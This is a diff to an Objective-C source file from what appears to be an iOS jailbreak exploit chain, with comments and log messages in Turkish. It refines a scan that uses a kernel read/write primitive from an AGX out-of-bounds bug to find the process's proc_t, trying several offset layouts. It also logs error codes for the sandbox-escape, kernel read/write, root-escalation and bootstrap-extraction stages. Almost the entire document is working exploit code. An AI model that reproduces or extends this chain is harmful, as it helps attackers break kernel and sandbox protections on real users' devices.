@@ -1,5 +1,6 @@
 #import "CoreEngine.h"
 #include <unistd.h>
+#include <string.h>
 #include <sys/sysctl.h>
 
 #import "sandbox_escape.h"
@@ -56,23 +57,45 @@ static NSString *const kDefaultEntitlementsPlist =
     }
 }
 
-// Walk allproc linked list via kread64 starting from kernproc hint if available
-- (uint64_t)resolveCurrentProcAddress {
+// Güvenli proc_t taraması: PID + PPID + Kernel Pointer doğrulaması
+- (uint64_t)resolveCurrentProcAddress:(CoreLogCallback)logCallback {
     uint64_t agxVa = krw_get_agx_va();
-    if (agxVa == 0) return 0;
+    if (agxVa == 0) {
+        [self emitLog:logCallback format:@"UYARI: krw_get_agx_va() 0 döndü."];
+        return 0;
+    }
 
     pid_t myPid = getpid();
-    // Scan nearby kernel heap pages mapped within AGX OOB window for matching p_pid (offset 0x60)
-    const uint64_t scanWindow = 0x400000ULL;
-    const uint64_t pidOffset = 0x60ULL;
-    const uint64_t ucredOffset = 0x1A8ULL;
+    pid_t myPpid = getppid();
 
-    for (uint64_t off = 0; off < scanWindow; off += 0x10ULL) {
-        uint64_t candidate = agxVa + off;
-        uint32_t pidVal = kread32(candidate + pidOffset);
-        if ((pid_t)pidVal == myPid) {
-            uint64_t ucredPtr = kread64(candidate + ucredOffset);
-            if ((ucredPtr & 0xFFFFFF0000000000ULL) == 0xFFFFFF0000000000ULL) {
+    // iOS 27.x / XNU arm64 için olası proc_t offset adayları (p_pid, p_ppid, p_ucred)
+    const struct {
+        uint64_t pidOff;
+        uint64_t ppidOff;
+        uint64_t ucredOff;
+    } layouts[] = {
+        { 0x60ULL, 0x64ULL, 0x1A8ULL },
+        { 0x60ULL, 0x64ULL, 0x1B0ULL },
+        { 0x68ULL, 0x6CULL, 0x1B8ULL }
+    };
+
+    // OOB penceresi içinde güvenli tarama alanı (1 MB)
+    const uint64_t scanWindow = 0x100000ULL;
+
+    for (size_t l = 0; l < sizeof(layouts) / sizeof(layouts[0]); l++) {
+        for (uint64_t off = 0; off < scanWindow; off += 0x10ULL) {
+            uint64_t candidate = agxVa + off;
+            uint32_t pidVal = kread32(candidate + layouts[l].pidOff);
+            if ((pid_t)pidVal != myPid) continue;
+
+            uint32_t ppidVal = kread32(candidate + layouts[l].ppidOff);
+            if ((pid_t)ppidVal != myPpid) continue;
+
+            uint64_t ucredPtr = kread64(candidate + layouts[l].ucredOff);
+            // Geçerli PAC/untagged kernel heap pointer kontrolü
+            if ((ucredPtr & 0xFFFF000000000000ULL) != 0 && ucredPtr > 0xFFFFFF0000000000ULL) {
+                [self emitLog:logCallback format:@"Bilgi: proc_t eşleşti (layout %zu, pidOff=0x%llx, ucredOff=0x%llx)",
+                      l, layouts[l].pidOff, layouts[l].ucredOff];
                 return candidate;
             }
         }
@@ -92,16 +115,17 @@ static NSString *const kDefaultEntitlementsPlist =
     self.sandboxHandle = se_init("/var/mobile");
     double t1 = po_end_timer_ms("faz1_sandbox");
     if (self.sandboxHandle < 0) {
-        [self emitLog:logCallback format:@"HATA: Sandbox Escape başarısız (%.2f ms).", t1];
+        [self emitLog:logCallback format:@"HATA: Sandbox Escape başarısız (kod=%lld, %.2f ms).", self.sandboxHandle, t1];
         return NO;
     }
-    [self emitLog:logCallback format:@"OK: Sandbox Escape tamamlandı (handle=%lld, %.2f ms).", self.sandboxHandle, t1];
+    [self emitLog:logCallback format:@"OK: Sandbox katmanı hazır (handle=%lld, %.2f ms).", self.sandboxHandle, t1];
 
     // --- FAZ 2.1: Kernel RW ---
     po_begin_timer("faz2_krw");
     [self emitLog:logCallback format:@"[2/5] AGX/IOSurface Kernel R/W başlatılıyor..."];
-    if (krw_init() != 0) {
-        [self emitLog:logCallback format:@"HATA: krw_init başarısız."];
+    int krwRet = krw_init();
+    if (krwRet != 0) {
+        [self emitLog:logCallback format:@"HATA: krw_init başarısız (hata kodu=%d).", krwRet];
         [self shutdownAndCleanup];
         return NO;
     }
@@ -111,15 +135,16 @@ static NSString *const kDefaultEntitlementsPlist =
     // --- FAZ 2.2: Root Escalation & Entitlements ---
     po_begin_timer("faz2_root");
     [self emitLog:logCallback format:@"[3/5] Süreç (PID %d) bulunuyor ve Root/Entitlements uygulanıyor...", getpid()];
-    self.currentProcAddr = [self resolveCurrentProcAddress];
+    self.currentProcAddr = [self resolveCurrentProcAddress:logCallback];
     if (self.currentProcAddr == 0) {
-        [self emitLog:logCallback format:@"HATA: Çekirdek proc_t adresi bulunamadı (offset kalibrasyonu gerekli)."];
+        [self emitLog:logCallback format:@"HATA: Çekirdek proc_t adresi bulunamadı (iOS 27.2 offset kalibrasyonu gerekli)."];
         [self shutdownAndCleanup];
         return NO;
     }
 
-    if (elevate_to_root(self.currentProcAddr) != 0 || !verify_root_privileges()) {
-        [self emitLog:logCallback format:@"HATA: Root yetkisi (UID 0) doğrulanamadı."];
+    int rootRet = elevate_to_root(self.currentProcAddr);
+    if (rootRet != 0 || !verify_root_privileges()) {
+        [self emitLog:logCallback format:@"HATA: Root yetkisi (UID 0) doğrulanamadı (ret=%d, uid=%d).", rootRet, getuid()];
         [self shutdownAndCleanup];
         return NO;
     }
@@ -157,10 +182,15 @@ static NSString *const kDefaultEntitlementsPlist =
     }
 
     if (bootstrapTarPath.length > 0) {
-        if (!bi_extract_bootstrap(bootstrapTarPath.UTF8String, "/var/jb")) {
-            [self emitLog:logCallback format:@"HATA: Bootstrap arşivi açılamadı: %@", bootstrapTarPath];
-            [self shutdownAndCleanup];
-            return NO;
+        if (access(bootstrapTarPath.UTF8String, F_OK) == 0) {
+            if (!bi_extract_bootstrap(bootstrapTarPath.UTF8String, "/var/jb")) {
+                [self emitLog:logCallback format:@"HATA: Bootstrap arşivi açılamadı: %@", bootstrapTarPath];
+                [self shutdownAndCleanup];
+                return NO;
+            }
+            [self emitLog:logCallback format:@"OK: Bootstrap arşivi açıldı."];
+        } else {
+            [self emitLog:logCallback format:@"UYARI: Bootstrap arşivi bulunamadı (%@), çıkarma adımı atlandı.", bootstrapTarPath];
         }
     }
 
@@ -198,12 +228,12 @@ static NSString *const kDefaultEntitlementsPlist =
 }
 
 - (void)shutdownAndCleanup {
-    pp_safe_cleanup();
     if (self.sandboxHandle >= 0) {
         se_release(self.sandboxHandle);
         self.sandboxHandle = -1;
     }
     self.currentProcAddr = 0;
+    pp_safe_cleanup();
 }
 
 @end
